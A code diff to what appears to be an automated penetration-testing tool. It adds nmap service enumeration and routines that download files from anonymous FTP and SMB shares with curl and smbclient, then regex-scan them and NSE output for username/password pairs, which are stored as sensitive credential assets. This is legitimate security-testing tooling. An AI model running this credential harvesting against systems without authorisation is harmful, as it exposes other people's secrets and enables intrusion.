@@ -34,6 +34,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "ftp_enum": ftp_enum,
         "smb_enum": smb_enum,
         "snmp_enum": snmp_enum,
+        "service_enum": service_enum,
         "content_discovery": content_discovery,
         "vuln_scan": vuln_scan,
         "sqli_test": sqli_test,
@@ -175,11 +176,19 @@ def ftp_enum(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         return result
     text = ctx.read_text(listing, 512_000)
     entries = _ftp_entries(text)
+    harvested = _ftp_harvest(ctx, host, out, entries)
+    for cred in harvested:
+        result.assets.append(AssetCandidate(
+            "credential", f"credential:harvested:{host}:{cred['username']}",
+            {"username": cred["username"], "password": cred["password"], "host": host,
+             "source": "ftp", "candidate": True, "valid": None}, sensitive=True))
     value = {"type": "ftp_anonymous", "host": host, "allowed": True, "entries": entries}
     result.assets.append(AssetCandidate("finding", f"ftp:anonymous:{host}", value))
     result.facts.append(IntentFact("ftp.anonymous", value, "ftp_enum"))
-    result.summary = f"anonymous FTP on {host}: {len(entries)} entrie(s) listed"
-    result.artifacts = {"allowed": True, "entries": len(entries), "results": listing.name}
+    result.summary = f"anonymous FTP on {host}: {len(entries)} entrie(s) listed" + (
+        f", {len(harvested)} credential candidate(s)" if harvested else "")
+    result.artifacts = {"allowed": True, "entries": len(entries), "credentials": len(harvested), "results": listing.name}
+    result.sensitive = bool(harvested)
     return result
 
 
@@ -203,11 +212,19 @@ def smb_enum(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         return result
     text = ctx.read_text(result.stdout_path, 512_000) + "\n" + ctx.read_text(result.stderr_path, 128_000)
     shares = _smb_shares(text)
+    harvested = _smb_harvest(ctx, host, out, shares)
+    for cred in harvested:
+        result.assets.append(AssetCandidate(
+            "credential", f"credential:harvested:{host}:{cred['username']}",
+            {"username": cred["username"], "password": cred["password"], "host": host,
+             "source": "smb", "candidate": True, "valid": None}, sensitive=True))
     value = {"type": "smb_anonymous", "host": host, "shares": shares}
     result.assets.append(AssetCandidate("finding", f"smb:shares:{host}", value))
     result.facts.append(IntentFact("smb.shares", value, "smb_enum"))
-    result.summary = f"SMB shares on {host}: {len(shares)} listed"
-    result.artifacts = {"shares": len(shares)}
+    result.summary = f"SMB shares on {host}: {len(shares)} listed" + (
+        f", {len(harvested)} credential candidate(s)" if harvested else "")
+    result.artifacts = {"shares": len(shares), "credentials": len(harvested)}
+    result.sensitive = bool(harvested)
     if not shares:
         result.limitations.append("no non-administrative shares exposed anonymously")
     return result
@@ -237,6 +254,54 @@ def snmp_enum(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     result.facts.append(IntentFact("snmp.public", value, "snmp_enum"))
     result.summary = f"SNMP public community on {host} responded"
     result.artifacts = {"responded": True}
+    return result
+
+
+def service_enum(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    host = intent.target
+    ports = intent.payload.get("ports") or []
+    out = ctx.artifact_dir(intent)
+    xml = out / "service-enum.xml"
+    cmd = Command(
+        label="service_enum", tool="nmap",
+        argv=["-Pn", "-sV", "-sC", "-p", ",".join(str(p) for p in ports),
+              "-oX", str(xml), "-oN", str(out / "service-enum.txt"), host],
+        targets=[_bare_host(host)],
+        timeout=ctx.app.config.offensive.timeouts.get("service_enum", 600),
+    )
+    result = ctx.run(cmd, out_dir=out)
+    if not result.succeeded:
+        return result
+    run = parse_nmap_xml_file(xml)
+    if run.parse_error:
+        result.limitations.append(f"nmap output could not be fully parsed: {run.parse_error}")
+    n_findings = 0
+    harvested: list[dict] = []
+    seen: set[tuple[str, str]] = set()
+    for h in run.hosts:
+        address = h.address or host
+        for port in h.ports:
+            for script_id, output in port.scripts.items():
+                value = {"type": "nse", "host": address, "port": port.port,
+                         "protocol": port.protocol, "script": script_id,
+                         "output": _clip(output, 4000)}
+                result.assets.append(AssetCandidate("finding", f"nse:{address}:{port.port}:{script_id}", value))
+                result.facts.append(IntentFact("service.enum", value, "service_enum"))
+                n_findings += 1
+                for cred in _harvest_credentials(output):
+                    if (cred["username"], cred["password"]) in seen:
+                        continue
+                    seen.add((cred["username"], cred["password"]))
+                    harvested.append(cred)
+    for cred in harvested:
+        result.assets.append(AssetCandidate(
+            "credential", f"credential:harvested:{host}:{cred['username']}",
+            {"username": cred["username"], "password": cred["password"], "host": host,
+             "source": "service_enum", "candidate": True, "valid": None}, sensitive=True))
+    result.summary = f"service enum on {host}: {n_findings} script result(s)" + (
+        f", {len(harvested)} credential candidate(s)" if harvested else "")
+    result.artifacts = {"findings": n_findings, "credentials": len(harvested), "results": xml.name}
+    result.sensitive = bool(harvested)
     return result
 
 
@@ -851,6 +916,72 @@ def _bare_host(value: str) -> str:
         if port.isdigit():
             return host
     return value
+
+
+_CRED_RE = re.compile(
+    r"(?i)(?:username|user|login|account)\s*[:=]\s*([^\s,;]{1,64})\s+"
+    r"(?:password|passwd|pass)\s*[:=]\s*([^\s,;]{1,128})"
+)
+
+
+def _harvest_credentials(text: str) -> list[dict]:
+    found: list[dict] = []
+    seen: set[tuple[str, str]] = set()
+    for m in _CRED_RE.finditer(text):
+        username, password = m.group(1), m.group(2)
+        if username.lower() in ("username", "user", "login", "account"):
+            continue
+        if (username, password) in seen:
+            continue
+        seen.add((username, password))
+        found.append({"username": username, "password": password})
+    return found
+
+
+def _ftp_harvest(ctx: ToolContext, host: str, out: Path, entries: list[str]) -> list[dict]:
+    dl = out / "downloads"
+    dl.mkdir(parents=True, exist_ok=True)
+    creds: list[dict] = []
+    seen: set[tuple[str, str]] = set()
+    for name in entries[:50]:
+        path = dl / name.replace("/", "_").replace("\\", "_")
+        r = ctx.run(Command(label="ftp_download", tool="curl",
+                            argv=["-s", "--connect-timeout", "10", "--max-time", "30",
+                                  "--user", "anonymous:anonymous", "-o", str(path),
+                                  f"ftp://{host}/{name}"],
+                            targets=[_bare_host(host)], timeout=90), out_dir=out)
+        if not r.succeeded:
+            continue
+        for cred in _harvest_credentials(ctx.read_text(path, 512_000)):
+            if (cred["username"], cred["password"]) in seen:
+                continue
+            seen.add((cred["username"], cred["password"]))
+            creds.append(cred)
+    return creds
+
+
+def _smb_harvest(ctx: ToolContext, host: str, out: Path, shares: list[dict]) -> list[dict]:
+    creds: list[dict] = []
+    seen: set[tuple[str, str]] = set()
+    for share in shares[:10]:
+        name = share["name"]
+        dl = out / "shares" / name.replace("/", "_")
+        dl.mkdir(parents=True, exist_ok=True)
+        r = ctx.run(Command(label="smb_download", tool="smbclient",
+                            argv=["-N", f"//{host}/{name}", "-c",
+                                  "prompt OFF; mget *.txt *.cfg *.conf *.ini *.bak *.log *.md *.yml *.yaml 2>/dev/null"],
+                            targets=[host], timeout=120), out_dir=dl)
+        if not r.succeeded:
+            continue
+        for path in dl.iterdir():
+            if not path.is_file():
+                continue
+            for cred in _harvest_credentials(ctx.read_text(path, 512_000)):
+                if (cred["username"], cred["password"]) in seen:
+                    continue
+                seen.add((cred["username"], cred["password"]))
+                creds.append(cred)
+    return creds
 
 
 def _ftp_entries(text: str) -> list[str]:
